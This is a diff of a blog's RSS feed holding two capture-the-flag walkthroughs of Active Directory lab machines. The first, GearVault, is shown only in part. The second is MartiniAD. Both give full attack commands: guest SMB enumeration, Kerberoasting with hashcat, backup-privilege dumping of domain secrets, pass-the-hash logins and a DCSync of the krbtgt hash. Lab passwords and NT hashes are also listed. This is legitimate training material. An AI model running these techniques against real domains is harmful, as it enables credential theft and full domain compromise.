+</span></span></code></pre></div><p><img alt="RunasCs" loading="lazy" src="/images/hsm/gearvault/41.png"></p>
+<p><img alt="Shell as c.sanches" loading="lazy" src="/images/hsm/gearvault/42.png"></p>
+<hr>
+<h3 id="cit-recruitment">C:\IT Recruitment</h3>
+<p>Inside <code>C:\IT</code> I found three directories:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Logs
+</span></span><span style="display:flex;"><span>Scripts
+</span></span><span style="display:flex;"><span>Tools
+</span></span></code></pre></div><p><img alt="C:\\IT directories" loading="lazy" src="/images/hsm/gearvault/43.png"></p>
+<p>Recursively listing them showed a backup script:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>Get-ChildItem -Recurse
+</span></span></code></pre></div><p><img alt="C:\\IT recursive listing" loading="lazy" src="/images/hsm/gearvault/44.png"></p>
+<p><code>Backup-SystemSTate.ps1</code> contained credentials for <code>svc-backup</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Backup#Svc2026
+</span></span></code></pre></div><p><img alt="Backup script credentials" loading="lazy" src="/images/hsm/gearvault/45.png"></p>
+<p>The account was disabled:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb DC01.gearvault.local -u svc-backup -p <span style="color:#e6db74">&#39;Backup#Svc2026&#39;</span> --shares
+</span></span></code></pre></div><p><img alt="svc-backup disabled" loading="lazy" src="/images/hsm/gearvault/46.png"></p>
+<p>BloodHound confirmed the same.</p>
+<p><img alt="BloodHound disabled account" loading="lazy" src="/images/hsm/gearvault/47.png"></p>
+<p>In <code>C:\IT\Tools</code> there was a helper named <code>Unlock-Account.exe</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>PS C:\IT&gt; dir
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    Directory<span style="color:#960050;background-color:#1e0010">:</span> C:\IT
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Mode          LastWriteTime         Length Name
+</span></span><span style="display:flex;"><span>----          -------------         ------ ----
+</span></span><span style="display:flex;"><span>d-----  <span style="color:#ae81ff">10</span>/<span style="color:#ae81ff">18</span>/<span style="color:#ae81ff">2026</span>  <span style="color:#ae81ff">9</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">02</span> AM                Logs
+</span></span><span style="display:flex;"><span>d-----  <span style="color:#ae81ff">10</span>/<span style="color:#ae81ff">9</span>/<span style="color:#ae81ff">2026</span>   <span style="color:#ae81ff">4</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">22</span> PM                Scripts
+</span></span><span style="display:flex;"><span>d-----  <span style="color:#ae81ff">10</span>/<span style="color:#ae81ff">17</span>/<span style="color:#ae81ff">2026</span>  <span style="color:#ae81ff">1</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">20</span> PM                Tools
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PS C:\IT&gt; cd Tools
+</span></span><span style="display:flex;"><span>PS C:\IT\Tools&gt; dir
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    Directory<span style="color:#960050;background-color:#1e0010">:</span> C:\IT\Tools
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Mode          LastWriteTime         Length Name
+</span></span><span style="display:flex;"><span>----          -------------         ------ ----
+</span></span><span style="display:flex;"><span>-a----  <span style="color:#ae81ff">10</span>/<span style="color:#ae81ff">7</span>/<span style="color:#ae81ff">2026</span>   <span style="color:#ae81ff">7</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">02</span> PM          <span style="color:#ae81ff">32256</span> ntrights.exe
+</span></span><span style="display:flex;"><span>-a----  <span style="color:#ae81ff">10</span>/<span style="color:#ae81ff">17</span>/<span style="color:#ae81ff">2026</span>  <span style="color:#ae81ff">1</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">20</span> PM           <span style="color:#ae81ff">5120</span> Unlock-Account.exe
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PS C:\IT\Tools&gt; ./Unlock-Account.exe svc-backup
+</span></span><span style="display:flex;"><span>enabled + unlocked<span style="color:#960050;background-color:#1e0010">:</span> svc-backup
+</span></span></code></pre></div><p><img alt="Unlock account" loading="lazy" src="/images/hsm/gearvault/48.png"></p>
+<p>NetExec now authenticated successfully.</p>
+<p><img alt="svc-backup works" loading="lazy" src="/images/hsm/gearvault/49.png"></p>
+<hr>
+<h3 id="domain-controller-administrator-access">Domain Controller Administrator Access</h3>
+<p>The <code>svc-backup</code> account had backup privileges, so I used the NetExec <code>backup_operator</code> module to dump the Domain Controller secrets:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb DC01.gearvault.local -u <span style="color:#e6db74">&#39;svc-backup&#39;</span> -p <span style="color:#e6db74">&#39;Backup#Svc2026&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  --smb-timeout <span style="color:#ae81ff">30</span> -M backup_operator
+</span></span></code></pre></div><p><img alt="backup_operator module" loading="lazy" src="/images/hsm/gearvault/50.png"></p>
+<p>This returned the Administrator hash:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>dd8b98b5c8b8465dcee4360c9581aca9
+</span></span></code></pre></div><p>I authenticated with the hash using evil-winrm-py:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm-py -i DC01.gearvault.local -u Administrator -H <span style="color:#e6db74">&#39;dd8b98b5c8b8465dcee4360c9581aca9&#39;</span>
+</span></span></code></pre></div><p><img alt="Administrator shell" loading="lazy" src="/images/hsm/gearvault/51.png"></p>
+<p><img alt="Privileges" loading="lazy" src="/images/hsm/gearvault/53.png"></p>
+<p><img alt="Final shell" loading="lazy" src="/images/hsm/gearvault/54.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>shop_svc:sysadmin via db_owner escalation
+</span></span><span style="display:flex;"><span>b.brown:BrowN!!!2026
+</span></span><span style="display:flex;"><span>m.kelly:Password123!
+</span></span><span style="display:flex;"><span>c.sanches:Password123!
+</span></span><span style="display:flex;"><span>svc-backup:Backup#Svc2026
+</span></span><span style="display:flex;"><span>Administrator:dd8b98b5c8b8465dcee4360c9581aca9
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:FLAG[sqli_t0_rce_0n_web01]
+</span></span><span style="display:flex;"><span>root:FLAG[SeBackupPrivilege_ftw]
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>MartiniAD - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/martiniad/</link>
       <pubDate>Sat, 22 Aug 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hsm/martiniad/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform:&lt;/strong&gt; HackSmarter&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; &lt;code&gt;Easy&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS:&lt;/strong&gt; Windows&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.200.84.4&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target IP:&lt;/strong&gt; &lt;code&gt;10.1.179.33&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the Active Directory environment, identify exposed credentials, perform Kerberoasting to recover a service account password, and obtain the &lt;code&gt;krbtgt&lt;/code&gt; NT hash.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;p&gt;The initial scan revealed a typical Active Directory Domain Controller.&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;53/tcp    open  domain
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;88/tcp    open  kerberos-sec
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;135/tcp   open  msrpc
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;139/tcp   open  netbios-ssn
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;389/tcp   open  ldap
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;445/tcp   open  microsoft-ds
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;464/tcp   open  kpasswd5
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;593/tcp   open  http-rpc-epmap
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;636/tcp   open  ldapssl
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3268/tcp  open  globalcatLDAP
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3269/tcp  open  globalcatLDAPssl
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3389/tcp  open  ms-wbt-server
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;5985/tcp  open  wsman
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;9389/tcp  open  adws
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan also revealed the domain name:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the MartiniAD machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackSmarter</li>
+<li><strong>Difficulty:</strong> <code>Easy</code></li>
+<li><strong>OS:</strong> Windows</li>
+<li><strong>Attacker IP:</strong> <code>10.200.84.4</code></li>
+<li><strong>Target IP:</strong> <code>10.1.179.33</code></li>
+</ul>
+<p>The objective was to enumerate the Active Directory environment, identify exposed credentials, perform Kerberoasting to recover a service account password, and obtain the <code>krbtgt</code> NT hash.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<p>The initial scan revealed a typical Active Directory Domain Controller.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>53/tcp    open  domain
+</span></span><span style="display:flex;"><span>88/tcp    open  kerberos-sec
+</span></span><span style="display:flex;"><span>135/tcp   open  msrpc
+</span></span><span style="display:flex;"><span>139/tcp   open  netbios-ssn
+</span></span><span style="display:flex;"><span>389/tcp   open  ldap
+</span></span><span style="display:flex;"><span>445/tcp   open  microsoft-ds
+</span></span><span style="display:flex;"><span>464/tcp   open  kpasswd5
+</span></span><span style="display:flex;"><span>593/tcp   open  http-rpc-epmap
+</span></span><span style="display:flex;"><span>636/tcp   open  ldapssl
+</span></span><span style="display:flex;"><span>3268/tcp  open  globalcatLDAP
+</span></span><span style="display:flex;"><span>3269/tcp  open  globalcatLDAPssl
+</span></span><span style="display:flex;"><span>3389/tcp  open  ms-wbt-server
+</span></span><span style="display:flex;"><span>5985/tcp  open  wsman
+</span></span><span style="display:flex;"><span>9389/tcp  open  adws
+</span></span></code></pre></div><p>The scan also revealed the domain name:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>DC01.DRY.MARTINI.BARS
+</span></span></code></pre></div><p>To simplify name resolution, I added the domain to <code>/etc/hosts</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>echo <span style="color:#e6db74">&#34;10.1.140.107 DRY.MARTINI.BARS&#34;</span> | sudo tee -a /etc/hosts
+</span></span></code></pre></div><hr>
+<h3 id="smb-enumeration">SMB Enumeration</h3>
+<p>I first tested SMB using anonymous credentials.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.140.107 -u <span style="color:#e6db74">&#39;&#39;</span> -p <span style="color:#e6db74">&#39;&#39;</span> --shares
+</span></span></code></pre></div><p>An unusual share named <strong>notes</strong> was visible, although anonymous users did not have access to it.</p>
+<p><img alt="Anonymous SMB Enumeration" loading="lazy" src="/images/hsm/martiniad/nxc_null.png"></p>
+<p>Since Windows environments commonly expose the Guest account, I tested it next.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.140.107 -u guest -p <span style="color:#e6db74">&#39;&#39;</span> --shares
+</span></span></code></pre></div><p>The Guest account authenticated successfully and had read/write access to the <strong>notes</strong> share, along with read access to the <code>IPC$</code> share.</p>
+<p><img alt="Guest SMB Enumeration" loading="lazy" src="/images/hsm/martiniad/nxc_guest.png"></p>
+<p>Because the Guest account could access <code>IPC$</code>, I enumerated the domain users.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.140.107 -u guest -p <span style="color:#e6db74">&#39;&#39;</span> --rid
+</span></span></code></pre></div><p><img alt="RID Enumeration" loading="lazy" src="/images/hsm/martiniad/found_users.png"></p>
+<p>The following accounts were discovered:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Administrator
+</span></span><span style="display:flex;"><span>Guest
+</span></span><span style="display:flex;"><span>krbtgt
+</span></span><span style="display:flex;"><span>DC01$
+</span></span><span style="display:flex;"><span>mprice
+</span></span><span style="display:flex;"><span>athena.t0
+</span></span><span style="display:flex;"><span>ATHENA_SVC
+</span></span></code></pre></div><hr>
+<h3 id="credential-discovery">Credential Discovery</h3>
+<p>Using the Guest account, I connected to the <code>notes</code> share.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>smbclient <span style="color:#ae81ff">\\\\</span>DRY.MARTINI.BARS<span style="color:#ae81ff">\\</span>notes -U guest
+</span></span></code></pre></div><p>Inside the share I found a file named <code>notes.txt</code>.</p>
+<p><img alt="notes.txt" loading="lazy" src="/images/hsm/martiniad/found_notes_txt.png"></p>
+<p>After downloading and reading the file, it contained credentials for the <code>mprice</code> account.</p>
+<p><img alt="Credentials in notes.txt" loading="lazy" src="/images/hsm/martiniad/cat_notes.png"></p>
+<p>I verified the credentials against SMB.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.140.107 -u mprice -p <span style="color:#e6db74">&#39;*martini*&#39;</span> --shares
+</span></span></code></pre></div><p>The login was successful.</p>
+<p><img alt="Successful Login" loading="lazy" src="/images/hsm/martiniad/nxc_mprice.png"></p>
+<hr>
+<h2 id="credential-access">Credential Access</h2>
+<h3 id="kerberoasting">Kerberoasting</h3>
+<p>Although the <code>mprice</code> account was low privileged, it was sufficient to continue enumerating Active Directory.</p>
+<p>The <code>ATHENA_SVC</code> account appeared to be a service account, making it a suitable Kerberoasting target.</p>
+<p>I requested the available Service Principal Names (SPNs).</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>GetUserSPNs.py -dc-ip 10.1.140.107 DRY.MARTINI.BARS/mprice:<span style="color:#e6db74">&#39;*martini*&#39;</span> -outputfile misc/ker.krb
+</span></span></code></pre></div><p>The Kerberos service ticket was then cracked with Hashcat.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>hashcat -m <span style="color:#ae81ff">13100</span> -a <span style="color:#ae81ff">0</span> misc/ker.krb /opt/seclists/Passwords/Leaked-Databases/rockyou-75.txt
+</span></span></code></pre></div><p>The recovered password was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>1dirtymartini
+</span></span></code></pre></div><p>To verify the credentials, I authenticated using NetExec.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.140.107 -u athena.t0 -p <span style="color:#e6db74">&#39;1dirtymartini&#39;</span> --shares
+</span></span></code></pre></div><p>The output confirmed that <code>athena.t0</code> had administrative privileges on the domain.</p>
+<hr>
+<h2 id="domain-compromise">Domain Compromise</h2>
+<h3 id="dcsync">DCSync</h3>
+<p>With Domain Administrator credentials available, I could perform a DCSync attack to retrieve password hashes from Active Directory.</p>
+<p>To dump every account:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>secretsdump.py <span style="color:#e6db74">&#39;athena.t0:1dirtymartini@DC01.DRY.MARTINI.BARS&#39;</span>
+</span></span></code></pre></div><p>Since the objective was only to obtain the <code>krbtgt</code> hash, I limited the dump to that account.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>secretsdump.py -just-dc-user krbtgt <span style="color:#e6db74">&#39;athena.t0:1dirtymartini@DC01.DRY.MARTINI.BARS&#39;</span>
+</span></span></code></pre></div><p><img alt="KRBTGT Hash" loading="lazy" src="/images/hsm/martiniad/krbtgt_hash.png"></p>
+<p>The command successfully returned the NT hash for the <code>krbtgt</code> account.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>mprice:*martini*
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>athena.t0:1dirtymartini
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>krbtgt:22ebc290e67668629c8d0812662a9c51
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
